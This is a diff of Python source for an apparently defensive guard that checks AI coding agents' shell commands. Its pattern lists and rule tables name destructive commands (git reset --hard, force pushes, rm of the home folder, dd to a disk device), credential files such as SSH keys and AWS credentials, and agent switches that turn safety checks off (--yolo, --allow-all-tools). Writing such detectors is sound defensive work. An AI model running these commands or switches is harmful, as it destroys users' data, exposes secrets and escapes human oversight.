+        (_AgentVariable("QWEN_CODE_SIMPLE"), _AgentVariable("QWEN_CODE_SAFE_MODE"),
+         _AgentVariable("QWEN_HOME", ".qwen")),
+        _QWEN_SWITCHES,
+    ),
+    "copilot": _AgentProgram(
+        frozenset(), (), _COPILOT_SWITCHES,
+        (_Switch(("--allow-all-tools",)), _Switch(("--allow-all-paths",)), _Switch(("--allow-all-urls",)),
+         _Switch(("--allow-all",)), _Switch(("--yolo",)), _Switch(("--trust-folder",))),
+        (_AgentVariable("COPILOT_ALLOW_ALL"), _AgentVariable("COPILOT_HOME", ".copilot")),
+        _COPILOT_SWITCHES,
+    ),
+    "grok": _AgentProgram(frozenset(), (), _GROK_SWITCHES, (_Switch(("--always-approve",)),), (), _GROK_SWITCHES),
+    # agent-sentinel's own command that lets a call it refused run once (0.15.0): only a person may give it.
+    "agent-sentinel": _AgentProgram(
+        frozenset({("allow-once",)}), (),
+        "https://github.com/FarooqAzamdogar/agent-sentinel this project's own command, agent_sentinel/"
+        "cli_allow_once.py (read 2026-12-10)",
     ),
 }
+# The variables of those programs, by their name in lowercase: the program and the variable.
+_AGENT_VARIABLES = {variable.name.lower(): (program, variable)
+                    for program, entry in _AGENT_PROGRAMS.items() for variable in entry.variables}
 # Every start of one of those subcommands, so that a line is read once whatever it holds.
 _AGENT_SUBCOMMAND_STARTS = {
     program: frozenset(path[:length] for path in entry.changing for length in range(1, len(path)))
@@ -4110,7 +4504,8 @@ _CD_PROGRAMS =frozenset({"cd", "chdir", "pushd", "set-location", "sl", "push-loc
 # may have an NTFS stream after it, which Windows opens as the folder itself (templates.FOLDER_STREAM).
 _PROTECTED_FOLDER = LazyPattern(
     r"(^|[\\/:])\.(git|github|vscode|cursor|claude|codeium|gemini|windsurf|codex|copilot|agent-sentinel|agents|"
-    r"claude-plugin|config" + FOLDER_STREAM + r"[\\/]git)" + FOLDER_STREAM + r"([\\/]|$)"
+    r"claude-plugin|codex-plugin|cursor-plugin|plugin|qwen|factory|junie|devin|grok|config" + FOLDER_STREAM
+    + r"[\\/]git)" + FOLDER_STREAM + r"([\\/]|$)"
     r"|(^|[\\/])\.[^\\/]*[*?\[]",  # a hidden folder spelled with a wildcard (cd .cl*)
     re.IGNORECASE,
 )
@@ -4181,6 +4576,10 @@ class _Folder(NamedTuple):
     # at start-up, so `doctor` does not list it among the start-up files (installed_code_names).
     metadata: tuple[str, ...] = ()
     secret: bool = True  # False: what it holds is code and no secret, so only a WRITE to an entry counts
+    # Entries deeper down, each a path below the folder in which a "*" stands for one folder or more of any
+    # name (".git": "modules/*/config", a submodule's own configuration). They are told by the path
+    # spelled out (_deeper_entries_pattern), and not followed through a wildcard in the folders before them.
+    deeper: tuple[str, ...] = ()
 
 
 class _File(NamedTuple):
@@ -4242,19 +4641,43 @@ _PROTECTED_FOLDERS = (
     _Folder(".codeium", whole="write"),
     _Folder(".gemini", whole="both"),
     _Folder(".windsurf", whole="both"),
+    # The folders of Qwen Code, Factory Droid, Junie and Devin, which the templates protect whole since 0.12, and
+    # Grok Build's (0.15): its hooks (".grok/hooks/*.json") and its configuration (".grok/config.toml"),
+    # the user's and a project's (docs.grok.com/build/features/hooks.md and settings/reference.md, as the
+    # research of 2026-12-10 quotes them).
+    _Folder(".qwen", whole="both"),
+    _Folder(".factory", whole="both"),
+    _Folder(".junie", whole="both"),
+    _Folder(".devin", whole="both"),
+    _Folder(".grok", whole="both"),
     _Folder(".codex", ("config.toml", "hooks.json", "requirements.toml", "skills"), whole="write"),
     # The skills of hosts that read the cross-agent folder (Codex keeps it read-only to the agent), and the
-    # manifest folder of a Claude Code plugin or marketplace.
+    # manifest folder of a Claude Code plugin or marketplace, and (0.15.0) those of Codex's, Cursor's and Grok
+    # Build's, and GitHub Copilot's plugins, which name the hooks and MCP servers a plugin starts.
     _Folder(".agents", whole="write"),
     _Folder(".claude-plugin", whole="write"),
-    _Folder(".git", ("hooks", "config")),
+    _Folder(".codex-plugin", whole="write"),
+    _Folder(".cursor-plugin", whole="write"),
+    _Folder(".plugin", whole="write"),
+    # A submodule's repository is kept in ".git/modules/NAME" (nested ones in ".git/modules/NAME/modules/SUB"),
+    # with a config and hooks of its own that git uses when it runs in the submodule; a linked working tree's
+    # own settings are in ".git/worktrees/NAME/config.worktree" (gitrepository-layout and git-worktree).
+    _Folder(".git", ("hooks", "config"), deeper=("modules/*/config", "modules/*/hooks", "worktrees/*/config.worktree")),
     # git's own configuration in the home folder (with ".gitconfig" below): it names the programs git runs.
     _Folder(".config", ("git",)),
     _Folder(".copilot", ("hooks", "settings.json", "config.json"), whole="write"),
+    # "extensions": Copilot CLI runs a project's .github/extensions/NAME/extension.mjs (or .cjs, .js) as Node code
+    # with the user's privileges, and since 1.0.124 in a trusted project without a launch prompt
+    # (docs.github.com, Copilot CLI extensions, and the 1.0.124 changelog, read 2026-12-10). "plugin" (0.15.0):
+    # where a Copilot plugin's manifest and marketplace can stand.
     _Folder(".github", ("copilot-instructions.md", "hooks", "copilot", "skills", "instructions", "agents", "prompts",
-                        "chatmodes", "mcp.json")),
+                        "chatmodes", "mcp.json", "extensions", "plugin")),
     _Folder(".vscode", ("settings.json", "tasks.json", "launch.json", "mcp.json")),
-    _Folder(".ssh", ("config", "id_rsa", "id_dsa", "id_ecdsa", "id_ed25519"), whole="both"),
+    # Every entry of ".ssh" counts; the ones named are also told by their name alone after a search lands on it
+    # (find / -name authorized_keys -exec ...). authorized_keys (and the older authorized_keys2) let a key log in,
+    # rc is run by sshd at each login, and environment sets the variables of each session (sshd(8)).
+    _Folder(".ssh", ("config", "id_rsa", "id_dsa", "id_ecdsa", "id_ed25519", "authorized_keys", "authorized_keys2",
+                     "rc", "environment"), whole="both"),
     _Folder(".aws", ("credentials", "config"), whole="both"),
     _Folder(".azure", whole="both"),
     _Folder(".docker", whole="both"),
@@ -4274,6 +4697,8 @@ _PROTECTED_FILES = (
     # these names is looked for on its own (CLAUDE.m?, AGENT?.md, .mcp.j*).
     _File("claude.md"), _File("claude.local.md"), _File("agents.md"), _File("memory.md"), _File("gemini.md"),
     _File(".mcp.json"), _File("mcp_config.json"), _File(".cursorrules"),
+    # An extension's manifest of Gemini CLI and of Qwen Code (0.15.0): its MCP servers, hooks and context file.
+    _File("gemini-extension.json"), _File("qwen-extension.json"),
     _File("claude_desktop_config.json"), _File(".claude.json"),
     # Credential files and the shell's start-up files. Every one of these begins with a ".", so a part
     # that spells one through a wildcard is already a hidden name (".e*", ".bash*"); looking for the bare
@@ -4300,7 +4725,7 @@ _PROTECTED_FILES = (
 # A search that may land in the user's own home folder still counts whatever name follows it, ordinary
 # word or not ("*\\settings.json", "~\\*\\credentials": see _at_the_top).
 _ORDINARY_WORDS = ("config", "hooks", "commands", "agents", "skills", "rules", "plugins", "dev-mods", "credentials",
-                   "settings.json", "git", "instructions", "prompts", "chatmodes")
+                   "settings.json", "git", "instructions", "prompts", "chatmodes", "extensions", "rc", "environment", "plugin")
 
 # ---- the four tests, worked out from that declaration --------------------------------------------------
 
@@ -4328,7 +4753,32 @@ def _folder_entries_pattern() -> str:
     folders = [folder for folder in _PROTECTED_FOLDERS if folder.name.startswith(".") and folder.entries]
     return _NAME_START + "(" + "|".join(
         re.escape(folder.name) + FOLDER_STREAM + r"[\\/](" + "|".join(map(re.escape, folder.entries)) + r")\b"
-        + _EXAMPLE_FILE for folder in folders) + ")"
+        + _EXAMPLE_FILE for folder in folders) + _deeper_entries_pattern() + ")"
+
+
+# The most parts of a path a "*" of _Folder.deeper stands for. git keeps a submodule's repository under
+# ".git/modules/" by the submodule's name, which may hold "/", and a nested one under "modules/" again: 16 is
+# the depth scan-repo reads there too (repo_scan), and a deeper path is not told by this test (SECURITY.md).
+_MAX_DEEPER_PARTS = 16
+
+
+def _deeper_entries_pattern() -> str:
+    """The alternatives of _folder_entries_pattern for the entries deeper down (_Folder.deeper), each led by a
+    "|": ".git/modules/NAME/config", ".git/modules/A/modules/B/hooks/pre-commit". A "*" is one part of a path
+    or more, at most _MAX_DEEPER_PARTS of them: unbounded, a word that repeats the folder's name hundreds of
+    times took seconds to read (each place it starts tried every separator after it)."""
+    found = []
+    for folder in _PROTECTED_FOLDERS:
+        for path in folder.deeper:
+            parts = path.split("/")
+            pattern = re.escape(folder.name) + FOLDER_STREAM + r"[\\/]"
+            for at, part in enumerate(parts):
+                if part == "*":
+                    pattern += r"(?:[^\\/]+[\\/]){1,%d}" % _MAX_DEEPER_PARTS
+                else:
+                    pattern += re.escape(part) + (r"\b" if at == len(parts) - 1 else r"[\\/]")
+            found.append("|" + pattern)
+    return "".join(found)
 
 
 # The read test and the write test. They differ in two places, and the declaration says where: a write to
@@ -5413,9 +5863,18 @@ def _findings(commands: list[_Command], values: dict[str, list[str]], folder: st
     for command in commands:
         pipelines.setdefault(command.pipeline, []).append(command)
     found: list[Finding] = []
+    remotes: dict[str, str] = {}  # the remotes the line has pointed elsewhere so far, by name: their hosts
     for command in commands:
         earlier = [other for other in pipelines[command.pipeline] if other.position < command.position]
-        found.extend(_command_findings(command, earlier, values))
+        if command.program == "git":
+            remotes.update(_git_remotes_named(list(command.words)))
+            found.extend(_named_push(finding, command, remotes)
+                         for finding in _command_findings(command, earlier, values))
+        else:
+            found.extend(_command_findings(command, earlier, values))
+        destroys = _destructive(command, earlier, values, folder)
+        if destroys is not None:
+            found.append(_finding(DESTRUCTIVE, command, destroys[1], destroys[0]))
     network_anywhere = any(finding.kind == NETWORK for finding in found)
     for command in commands:
         # bash <(curl ...), sh -c "$(curl ...)", source <(wget ...): a download run as a script.
@@ -5426,6 +5885,42 @@ def _findings(commands: list[_Command], values: dict[str, list[str]], folder: st
     if folder:
         found.extend(_run_in_folder(commands, values, folder))
     yield from found
+
+
+def _git_remotes_named(words: list[str]) -> dict[str, str]:
+    """The remotes a git command line points elsewhere, by name, with the host each now points at: git remote
+    add or set-url, and remote.<name>.url or pushurl set with git config or git -c (for that command's own
+    push too). Read from the text alone: what .git/config already holds is not opened."""
+    named: dict[str, str] = {}
+    remote = _git_remote_set(words)
+    if remote is not None:
+        named[remote[1]] = _git_url_host(remote[2])
+    for key, value in _git_destinations_set(words):
+        section, _, rest = key.partition(".")
+        if section.lower() == "remote":
+            named[rest.rpartition(".")[0]] = _git_destination(key, value)
+    return named
+
+
+def _named_push(finding: Finding, command: _Command, remotes: dict[str, str]) -> Finding:
+    """A git push's network finding, naming where it goes when the same line pointed the remote it names
+    elsewhere ("'git push' to 'backup' (gitcopies.example)"), or when it names a URL itself. Any other finding
+    as it is. The remote is the first word of git push that is no option, or the value of --repo."""
+    if finding.kind != NETWORK or finding.evidence != "'git push'":
+        return finding
+    following = list(command.words[len(_leading_options(list(command.words), _GIT_OPTIONS_WITH_VALUE)):])
+    read = _git_words(following[1:], "o", ("repo", "receive-pack", "exec", "push-option"))
+    repository = next((value for name, value in read.names if name == "repo" and value), None)
+    repository = repository or next(iter(read.plain), None)
+    if repository is None:
+        return finding
+    if repository in remotes:
+        where = f"to '{_shortened(repository)}' ({remotes[repository]})"
+    elif not _LOCAL_GIT_PATH.match(repository) and (_URL_HOST.match(repository) or ":" in repository):
+        where = f"to {_git_url_host(repository)}"
+    else:
+        return finding
+    return dataclasses.replace(finding, evidence=printable(f"'git push' {where}", limit=_EVIDENCE_CHARS))
 
 
 # ---- the folder a line starts in -------------------------------------------------------------------
@@ -5668,9 +6163,9 @@ def _shortened(word: str) -> str:
     return printable(word, limit=_WORD_IN_A_REASON)
 
 
-def _finding(kind: str, command: _Command, evidence: str) -> Finding:
+def _finding(kind: str, command: _Command, evidence: str, rule: str = "") -> Finding:
     words = tuple(word.lower() for word in command.words[:4])
-    return Finding(kind, command.program, words, printable(evidence, limit=_EVIDENCE_CHARS))
+    return Finding(kind, command.program, words, printable(evidence, limit=_EVIDENCE_CHARS), rule)
 
 
 def _command_findings(command: _Command, earlier: list[_Command], values: dict[str, list[str]]) -> list[Finding]:
@@ -5840,6 +6335,8 @@ def _network(command: _Command, earlier: list[_Command], values: dict[str, list[
             return f"'git {' '.join(positional[:2])}'"
         if positional[:1] == ["archive"] and any(word.startswith("--remote") for word in words):
             return "'git archive --remote'"
+        if _git_remote_add_fetches(list(words)):
+            return "'git remote add -f', which fetches from the remote it adds"
     if program in ("npm", "pnpm", "yarn") and _subcommand(words) in ("publish", "unpublish"):
         return f"'{program} {_subcommand(words)}'"
     for word in (*words, *command.targets):
@@ -6251,7 +6748,12 @@ def _config_write(command: _Command, earlier: list[_Command], values: dict[str, 
         folder = _git_hooks_folder_set(list(words))
         if folder is not None:
             return f"'git' told to take its hooks from '{_shortened(folder)}'"
-    return _changes_what_an_agent_loads(command)
+        destination = _git_destination_changed(list(words))
+        if destination is not None:
+            return destination
+    if program == "launchctl" and command.words[:1] == ("submit",):
+        return "'launchctl submit', which leaves a job that launchd keeps running, and starts again when it stops"
+    return _changes_what_an_agent_loads(command) or _switched_off(command) or _a_lasting_setting(command)
 
 
 def _changes_what_an_agent_loads(command: _Command) -> str | None:
@@ -6292,6 +6794,130 @@ def _changes_what_an_agent_loads(command: _Command) -> str | None:
                 reading = False  # the options are still looked at
         after_option = False
     return None
+
+
+def _switched_off(command: _Command) -> str | None:
+    """An option that starts an agent program with its checks off (_AgentProgram.switches), in each form
+    the program's pages show for it: "--opt", "--opt value", "--opt=value", and for a short one "-s value",
+    "-svalue" and "-s=value"; a short one that takes no value also among others in one word ("-dy"). None
+    for any other option, and for an option given another value ("--permission-mode plan").
+
+    Words after a "--" are the prompt or another program's. Whether these programs take a long option
+    shortened ("--yol") no page read says, so a word that is the start of one of the program's options
+    listed here, and no option listed here itself, is unreadable; so is such an option given a value
+    chosen when the command runs ("--sandbox $MODE")."""
+    entry = _AGENT_PROGRAMS.get(command.program)
+    if entry is None or not entry.switches:
+        return None
+    long_names = [name for switch in entry.switches for name in switch.names if name.startswith("--")]
+    long_names += [option for option in entry.options if option.startswith("--")]
+    words = command.words
+    for at, word in enumerate(words):
+        if word == "--":
+            break
+        if not word.startswith("-") or word == "-":
+            continue
+        for switch in entry.switches:
+            given = _switch_given(word, words[at + 1:at + 2], switch)
+            if given is not None:
+                return f"'{command.program} {given}', which starts it with its checks off"
+        written = word.partition("=")[0].lower()
+        if written.startswith("--") and len(written) > 2 and written not in long_names:
+            meant = next((name for name in long_names if name.startswith(written)), None)
+            if meant is not None:
+                raise Unreadable(f"'{command.program}' is given '{_shortened(word)}', which may be '{meant}' "
+                                 f"shortened, if the program takes an option so")
+    return None
+
+
+def _switch_given(word: str, following: tuple[str, ...], switch: _Switch) -> str | None:
+    """The option and value one word (with the word after it) gives of a switch, as the operator is shown
+    it ("--sandbox danger-full-access"); None when it gives none of it, or a value that leaves the checks on."""
+    for name in switch.names:
+        if name.startswith("--"):
+            written, equals, value = word.partition("=")
+            if written.lower() != name:
+                continue
+            if not switch.values:
+                return name
+            given: str | None = value if equals else (following[0] if following else None)
+        elif not switch.values:
+            if re.fullmatch(r"-[A-Za-z]+", word) and name[1] in word[1:]:
+                return name
+            continue
+        elif word == name:
+            given = following[0] if following else None
+        elif word.startswith(name):
+            given = word[len(name):].removeprefix("=")
+        else:
+            continue
+        if given is None:
+            return None
+        if _AN_EXPANSION.search(given) or "`" in given:
+            raise Unreadable(f"the value of '{name}' is chosen when the command runs ('{_shortened(given)}')")
+        if given.lower() in switch.values:
+            return f"{name} {given}"
+    return None
+
+
+def _agents_started_with_checks_off(commands: list[_Command], budget: _Budget) -> Iterator[Finding]:
+    """config_write for each agent program the line runs while the same line sets one of its variables that
+    starts it with its checks off or with another folder of settings (_agent_variables_set): VAR=x claude,
+    env VAR=x codex, export VAR=x; claude, $env:VAR = 'x'; qwen. Set in an earlier call, a variable is no more
+    seen than any other the line does not show."""
+    for command in commands:
+        names = [name for program, name in budget.agents_set if program == command.program]
+        if names:
+            shown = ", ".join(dict.fromkeys(names))
+            yield _finding(CONFIG_WRITE, command, f"'{command.program}' run with {shown} set, which starts it "
+                                                  f"with its checks off or with another folder of settings")
+
+
+def _git_destinations_in_variables(commands: list[_Command], budget: _Budget, shell: str) -> Iterator[Finding]:
+    """config_write for each setting of GIT_DESTINATION_SETTINGS the line's GIT_CONFIG_KEY_<n> variables give,
+    wherever the line sets them and whether or not git runs in it (_git_variable_texts). It is put on the first
+    git command of the line, or on one with no program where the line runs no git: no allow_programs entry
+    lifts config_write, so the program it names decides nothing."""
+    command = next((command for command in commands if command.program == "git"), _Command("", (), (), shell, 0, 0))
+    for evidence in dict.fromkeys(budget.destinations_set):
+        yield _finding(CONFIG_WRITE, command, evidence)
+
+
+def _a_lasting_setting(command: _Command) -> str | None:
+    """A variable set for the user or the machine, so that every program started later gets it, where it
+    redirects an agent (repo_scan.redirects: every *_BASE_URL, the proxies, PATH, CLAUDE_CONFIG_DIR ...) or is
+    one of _AgentProgram.variables: setx NAME text, and [Environment]::SetEnvironmentVariable('NAME', 'text',
+    'User') with 'Machine', [EnvironmentVariableTarget]::User or any target but the process's own. None for a
+    variable of the process alone ($env:NAME = 'x', export NAME=x) and for any other variable. Unreadable
+    where such a call names its variable with something the line does not show."""
+    if command.program == "setx":
+        setting = _setx_setting(list(command.words))
+        if setting is None:
+            return None
+        name, how = setting[0], "setx"
+    elif command.shell == "powershell" and command.groups and any(
+            _DOTNET_SET_VARIABLE.search(word) for word in (command.written, *command.words)):
+        groups = command.groups
+        target = groups[-1].lower() if len(groups) >= 3 else _PROCESS_TARGETS[0]
+        if target in _PROCESS_TARGETS:
+            return None
+        name, how = groups[0], "SetEnvironmentVariable"
+    else:
+        return None
+    if _AN_EXPANSION.search(name) or _GROUP in name or "`" in name:
+        raise Unreadable(f"a variable is set for later sessions ({how}) under a name the line does not show "
+                         f"('{_shortened(name)}')")
+    # Here and not at the top: repo_scan is large, and only a line that sets such a variable needs it.
+    from .repo_scan import redirects
+
+    if name.lower() in _AGENT_VARIABLES or redirects(name):
+        return f"'{_shortened(name)}' set for later sessions ({how}): it redirects an agent or switches its checks off"
+    return None
+
+
+# What [Environment]::SetEnvironmentVariable is given as its target to set a variable of the process alone.
+_PROCESS_TARGETS = ("process", "0", "[environmentvariabletarget]::process",
+                    "[system.environmentvariabletarget]::process")
 
 
 def _agent_option(word: str, options: tuple[str, ...]) -> str | None:
@@ -6557,6 +7183,628 @@ def _encoded_label(label: str) -> str | None:
     if has_digit and has_letter and (_HEX_LABEL.fullmatch(label) or _BASE32_LABEL.fullmatch(label)):
         return "a label that looks like hex or base32"
     return None
+
+
+# ---- destructive commands (see "Destructive commands" in the module docstring) -------------------------
+
+# Every rule a destructive finding names, with the safer way the agent is told about instead: policy.py puts it
+# after the neutral refusal and before the ref. The rule's name reaches the operator only, as a rule id does.
+DESTRUCTIVE_RULES: dict[str, str] = {
+    "destructive.git.reset-hard": "commit or stash the changes first, or use git reset --soft or --keep",
+    "destructive.git.reset-merge": "commit or stash the changes first, or use git reset --keep",
+    "destructive.git.checkout-paths": "commit or stash the changes first (git stash keeps them)",
+    "destructive.git.checkout-force": "commit or stash the changes first, then check out without --force",
+    "destructive.git.restore-worktree": "use git restore --staged to unstage, or git stash to keep the changes",
+    "destructive.git.switch-discard": "commit or stash the changes first, then switch without discarding them",
+    "destructive.git.clean-force": "run git clean -n first to see what it would remove",
+    "destructive.git.rm-force": "use git rm --cached, or git rm -n to see what it would remove",
+    "destructive.git.push-force": "use git push --force-with-lease",
+    "destructive.git.push-delete": "check that the branch or tag is merged and unused, and ask the person to delete it",
+    "destructive.git.push-mirror": "push the branches you mean by name",
+    "destructive.git.branch-force-delete": "use git branch -d, which keeps a branch that is not merged",
+    "destructive.git.abort": "keep the resolved files first (git stash or a copy), then abort",
+    "destructive.git.tag-delete": "keep the tag, or ask the person to delete it",
+    "destructive.git.reflog-delete": "leave the reflog alone: it is how lost commits are found again",
+    "destructive.git.stash-drop": "use git stash pop or git stash apply, which keep the changes",
+    "destructive.git.stash-clear": "use git stash list, and pop or apply the entries you need",
+    "destructive.git.worktree-remove-force": "use git worktree remove without --force, which keeps a worktree with "
+                                             "changes",
+    "destructive.git.rewrite-history": "rewrite history in a fresh clone, with a backup of the repository",
+    "destructive.git.update-ref-delete": "use git branch -d, which keeps a branch that is not merged",
+    "destructive.gh.repo-delete": "ask the person to delete the repository",
+    "destructive.gh.api-delete": "ask the person to make the deletion",
+    "destructive.fs.rm-root-or-home": "delete only what the task needs, by its path inside the working folder",
+    "destructive.fs.rm-git": "leave the .git folder alone: git's own commands change it safely",
+    "destructive.fs.rm-workdir": "delete only the files or folders the task needs, by name",
+    "destructive.fs.rm-outside-workdir": "delete inside the working folder or a temporary folder, or ask the person",
+    "destructive.fs.rm-no-workdir": "delete by a path inside the working folder or a temporary folder",
+    "destructive.fs.device-write": "do not write to a disk device or make a file system from here",
+    "destructive.fs.shred": "delete with rm, or move the file to a temporary folder",
+}
+# The rules that turn on the folder a line runs in, which a command written in a file (scan-repo, doctor) has
+# not: there a delete by a relative path or a variable says nothing (stands_in_any_folder).
+_RULES_OF_THE_FOLDER = frozenset({"destructive.fs.rm-workdir", "destructive.fs.rm-outside-workdir",
+                                  "destructive.fs.rm-no-workdir"})
+# From the most to the least harmful: of a command's targets, the one first in this order is named.
+_DELETE_RULES = ("destructive.fs.rm-root-or-home", "destructive.fs.rm-git", "destructive.fs.rm-workdir",
+                 "destructive.fs.rm-outside-workdir", "destructive.fs.rm-no-workdir")
+_ROOT_OR_HOME, _GIT_FOLDER, _WORKDIR, _OUTSIDE, _NO_WORKDIR = _DELETE_RULES
+
+
+def stands_in_any_folder(finding: Finding) -> bool:
+    """Whether a finding holds wherever the command runs: every one but a destructive finding of a delete
+    whose target is judged against the working folder (_RULES_OF_THE_FOLDER)."""
+    return finding.rule not in _RULES_OF_THE_FOLDER
+
+
+# ---- git and gh ----
+
+class _GitWords(NamedTuple):
+    """A git subcommand's words as its option reader sees them (_git_words)."""
+
+    letters: str  # every short option letter given
+    names: tuple[tuple[str, str], ...]  # long options given, lowercased without "--", with their values
+    plain: tuple[str, ...]  # the words that are no option, those after "--" too
+    paths: tuple[str, ...]  # the words after "--"
+
+
+def _git_words(words: Iterable[str], letters_with_value: str = "", names_with_value: tuple[str, ...] = ()
+               ) -> _GitWords:
+    """Read a git subcommand's words: groups of letters (-fdx), a letter whose value is the rest of its word or
+    the next word (letters_with_value), --name and --name=value (names_with_value take the next word when
+    they have no "="), and "--", after which every word is a path."""
+    words = list(words)
+    letters: list[str] = []
+    names: list[tuple[str, str]] = []
+    plain: list[str] = []
+    i = 0
+    while i < len(words):
+        word = words[i]
+        i += 1
+        if word == "--":
+            plain.extend(words[i:])
+            return _GitWords("".join(letters), tuple(names), tuple(plain), tuple(words[i:]))
+        if word.startswith("--"):
+            name, equals, value = word[2:].partition("=")
+            if not equals and name.lower() in names_with_value and i < len(words):
+                value, i = words[i], i + 1
+            names.append((name.lower(), value))
+        elif word.startswith("-") and len(word) > 1:
+            for at, letter in enumerate(word[1:], start=2):
+                letters.append(letter)
+                if letter in letters_with_value:
+                    i += 1 if at == len(word) else 0  # the value is the next word, or the rest of this one
+                    break
+        else:
+            plain.append(word)
+    return _GitWords("".join(letters), tuple(names), tuple(plain), ())
+
+
+def _given(read: _GitWords, letter: str, *names: str) -> bool:
+    """Whether the letter or one of the long names is given. git takes a long option by any start of its name
+    (a start that two options share it refuses), so a start counts as the name."""
+    return bool(letter) and letter in read.letters or any(
+        given and name.startswith(given) for given, _ in read.names for name in names)
+
+
+def _git_rule(subcommand: str, words: list[str]) -> str | None:
+    """The rule a git subcommand and its words fall under (from git-scm.com's page of each, and cc-safety-net's
+    list, read 2026-12-10), or None."""
+    if subcommand in ("filter-branch", "filter-repo"):
+        return "destructive.git.rewrite-history"
+    if subcommand == "reset":
+        read = _git_words(words)
+        return ("destructive.git.reset-hard" if _given(read, "", "hard") else
+                "destructive.git.reset-merge" if _given(read, "", "merge") else None)
+    if subcommand == "checkout":
+        read = _git_words(words, "bB", ("orphan", "pathspec-from-file"))
+        if _given(read, "f", "force"):
+            return "destructive.git.checkout-force"
+        # A branch is one word; files are given after "--", as ".", or after the commit they come from.
+        if read.paths or _given(read, "", "pathspec-from-file") or "." in read.plain or len(read.plain) > 1:
+            return "destructive.git.checkout-paths"
+        return None
+    if subcommand == "restore":
+        read = _git_words(words, "s", ("source", "pathspec-from-file"))
+        to_the_files = _given(read, "W", "worktree") or not _given(read, "S", "staged")
+        if to_the_files and (read.plain or _given(read, "", "pathspec-from-file")):
+            return "destructive.git.restore-worktree"
+        return None
+    if subcommand == "switch":
+        read = _git_words(words, "cC", ("orphan",))
+        return "destructive.git.switch-discard" if _given(read, "f", "force", "discard-changes") else None
+    if subcommand == "clean":
+        read = _git_words(words, "e", ("exclude",))
+        forced = _given(read, "f", "force") and not _given(read, "n", "dry-run")
+        return "destructive.git.clean-force" if forced else None
+    if subcommand == "rm":
+        read = _git_words(words, "", ("pathspec-from-file",))
+        forced = _given(read, "f", "force") and not _given(read, "n", "dry-run") and not _given(read, "", "cached")
+        return "destructive.git.rm-force" if forced else None
+    if subcommand == "push":
+        read = _git_words(words, "o", ("repo", "receive-pack", "exec", "push-option"))
+        if _given(read, "", "mirror"):
+            return "destructive.git.push-mirror"
+        # "+main" pushes main whatever the remote holds; ":old" pushes nothing over old, which deletes it.
+        if _given(read, "f", "force") or any(word.startswith("+") for word in read.plain):
+            return "destructive.git.push-force"
+        if _given(read, "d", "delete", "prune") or any(word.startswith(":") and word != ":" for word in read.plain):
+            return "destructive.git.push-delete"
+        return None
+    if subcommand == "branch":
+        read = _git_words(words, "u", ("set-upstream-to", "format", "sort", "points-at", "contains", "no-contains",
+                                       "merged", "no-merged"))
+        if "D" in read.letters or _given(read, "d", "delete") and _given(read, "f", "force"):
+            return "destructive.git.branch-force-delete"
+        return None
+    if subcommand in ("rebase", "merge"):
+        return "destructive.git.abort" if _given(_git_words(words, "sXCm"), "", "abort") else None
+    if subcommand == "tag":
+        return "destructive.git.tag-delete" if _given(_git_words(words, "mFu"), "d", "delete") else None
+    if subcommand == "update-ref":
+        return "destructive.git.update-ref-delete" if _given(_git_words(words, "m"), "d", "stdin") else None
+    read = _git_words(words, "m")
+    action = read.plain[0].lower() if read.plain else ""
+    if subcommand == "stash" and action in ("drop", "clear"):
+        return f"destructive.git.stash-{action}"
+    if subcommand == "worktree" and action == "remove" and _given(read, "f", "force"):
+        return "destructive.git.worktree-remove-force"
+    if subcommand == "reflog" and (action == "delete" or action == "expire" and any(
+            name.startswith("expire") and value.lower() in ("now", "all") for name, value in read.names)):
+        return "destructive.git.reflog-delete"
+    return None
+
+
+def _gh_rule(words: list[str]) -> str | None:
+    """gh repo delete, and gh api with the method DELETE (-X DELETE, -XDELETE, --method=DELETE)."""
+    lowered = [word.lower() for word in words]
+    if lowered[:2] == ["repo", "delete"]:
+        return "destructive.gh.repo-delete"
+    if lowered[:1] != ["api"]:
+        return None
+    for at, word in enumerate(lowered):
+        following = lowered[at + 1] if at + 1 < len(lowered) else ""
+        method = (word[2:] if word.startswith("-x") and len(word) > 2 else following if word in ("-x", "--method")
+                  else word.partition("=")[2] if word.startswith("--method=") else "")
+        if method == "delete":
+            return "destructive.gh.api-delete"
+    return None
+
+
+# ---- what a delete removes ----
+
+# rm's recursive option, and PowerShell's Remove-Item (and its aliases): its parameters that take a value, the
+# paths among them, and those that are switches. A start of a name counts as the name, as PowerShell takes it.
+_REMOVE_ITEM = frozenset({"remove-item", "ri"})
+_REMOVE_ITEM_ALIASES = frozenset({"rm", "del", "erase", "rd", "rmdir"})  # in PowerShell; cmd's own with /s
+_REMOVE_ITEM_SWITCHES = ("force", "confirm", "verbose", "debug")
+_REMOVE_ITEM_VALUES = ("path", "literalpath", "lp", "pspath", "filter", "include", "exclude", "credential",
+                       "stream")
+_REMOVE_ITEM_PATHS = ("path", "literalpath", "lp", "pspath")
+_CMD_SWITCH = LazyPattern(r"/[A-Za-z?](:\S*)?")
+# What find runs on each file it finds that deletes it.
+_FIND_DELETERS = frozenset({"rm", "rmdir", "unlink", "shred", "rimraf"})
+_FIND_LEADING = frozenset({"-H", "-L", "-P"})
+# The tests of find that choose some of what it finds (GNU find's manual).
+_FIND_TESTS = frozenset({"-name", "-iname", "-path", "-ipath", "-wholename", "-iwholename", "-regex", "-iregex",
+                         "-type", "-xtype", "-mtime", "-mmin", "-atime", "-amin", "-ctime", "-cmin", "-size", "-empty",
+                         "-user", "-group", "-uid", "-gid", "-nouser", "-nogroup", "-perm", "-lname", "-ilname",
+                         "-links", "-inum", "-samefile", "-used", "-executable", "-readable", "-writable"})
+# rsync's options that delete on the destination, and its options that take the next word as their value.
+_RSYNC_VALUES = frozenset({"-e", "--rsh", "-f", "--filter", "-T", "--temp-dir", "-M", "--remote-option",
+                           "--exclude", "--include", "--exclude-from", "--include-from", "--files-from",
+                           "--password-file", "--port", "--backup-dir", "--suffix", "--chmod", "--log-file",
+                           "--partial-dir", "--compare-dest", "--copy-dest", "--link-dest", "--timeout",
+                           "--bwlimit", "--max-size", "--min-size", "--rsync-path", "--out-format", "--chown"})
+# The package runners that may run rimraf (dcg's v0.18.0 notes: "including through npx, bunx"), and the
+# package managers whose subcommand runs a package (npm exec / npm x, pnpm dlx, yarn dlx, bun x).
+_PACKAGE_RUNNERS = frozenset({"npx", "bunx", "pnpx"})
+_RUNNER_SUBCOMMANDS = {"npm": ("exec", "x"), "pnpm": ("dlx",), "yarn": ("dlx",), "bun": ("x",)}
+_RUNNER_VALUES = frozenset({"-p", "--package", "-c", "--call"})
+# Writes to a disk itself, and making a file system on one (dd of=/dev/sda, mkfs.ext4, PowerShell's
+# Format-Volume and Clear-Disk).
